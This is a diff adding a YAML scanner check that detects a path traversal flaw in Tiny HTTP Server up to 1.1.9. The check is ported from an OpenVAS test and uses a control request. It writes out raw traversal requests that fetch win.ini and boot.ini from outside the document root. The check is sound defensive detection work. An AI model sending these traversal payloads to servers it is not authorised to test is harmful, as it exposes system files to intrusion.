@@ -1,0 +1,122 @@
+# Tiny HTTP Server <= 1.1.9 (Server: TinyServer) — path traversal to Windows system files
+#
+# Tiny HTTP Server serves files outside its document root when the request path carries "../"
+# sequences. The request is sent verbatim over a raw connection, because an HTTP client would
+# normalise the sequences away before sending.
+#
+# Detection (QoD 75):
+#   1. GET /: the Server header must start with "TinyServer" (product gate).
+#   2. Control: a traversal request for a random absent file must not return a 200 with
+#      system-file markers, so a server that answers every path alike is not reported.
+#   3. GET /../../../../../windows/win.ini and /../../../../../boot.ini: a reply carrying the
+#      "[fonts]" / "[extensions]" or "[boot loader]" section header is reported.
+# Only the section header line is recorded, never the file body. Read-only: GET requests.
+#
+# No CVE is assigned; CVSS is left at the heuristic value of the issue.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_tiny_http_server_file_disc_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: adds the absent-file control and the 200 status check.
+uid: e0b2753c-0849-4da4-b07d-918fc4c19b5e
+name: "Tiny HTTP Server path traversal"
+description: |
+  Tiny HTTP Server (Server: TinyServer) up to 1.1.9 follows "../" sequences in the request path and
+  returns files outside its document root. The check confirms the server from its Server header, sends
+  a traversal request verbatim for /windows/win.ini and /boot.ini, and reports the server when the reply
+  carries the system file's section header. A request for a random absent file must not carry such a
+  header, so a server that answers every path alike is not reported. Only the matching section header is
+  recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [tiny-http-server, tinyserver, path-traversal, file-read, windows]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# references: none public
+  # OpenVAS/Greenbone NASL 2014/gb_tiny_http_server_file_disc_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, headers: {}}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: null}
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {connected: false, banner: null}
+
+  - id: init-found
+    action: set_var
+    var_name: found
+    var_value: ""
+
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: probe-gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /../../../../../windows/{{rnd.name}}.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 8
+    condition: 'gate.status > 0 && "server" in gate.headers && stridx(gate.headers["server"], "TinyServer") >= 0'
+    store_as: ctl
+
+  # ------------------------------------------- one iteration per file
+  - id: probe-file
+    action: tcp_connect
+    loop:
+      over:
+        - {path: "windows/win.ini", pat: "\\[(fonts|extensions)\\]"}
+        - {path: "boot.ini", pat: "\\[boot loader\\]"}
+      var: f
+    port: "{{port}}"
+    send: "GET /../../../../../{{f.path}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 8
+    condition: 'found == "" && ctl.connected == true'
+    store_as: resp
+
+  - id: judge
+    action: script
+    condition: 'found == "" && ctl.connected == true'
+    store_as: found
+    code: |
+      let b = if type_of(resp.banner) == "string" { resp.banner } else { "" };
+      let bc = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = eregmatch("(" + f.pat + ")", b);
+      let ctl_clean = ctl.connected == true && !ereg("\\[(fonts|extensions|boot loader)\\]", bc);
+      if ctl_clean && hit.len() > 1 && ereg("^HTTP/1\\.[01] 200", b) { f.path + ": " + hit[1] } else { "" }
+
+  - id: report
+    action: match
+    source: found
+    pattern: "\\["
+    condition: 'found != ""'
+    on_match:
+      finding:
+        title: "Tiny HTTP Server path traversal"
+        description: "A request path with ../ sequences returned a Windows system file from outside the document root of the Tiny HTTP Server, while the same request for a random absent file did not."
+        remediation: "Replace Tiny HTTP Server with a maintained web server; no fixed version of this server is known."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /../../../../../{{found}}"
+      stop: true
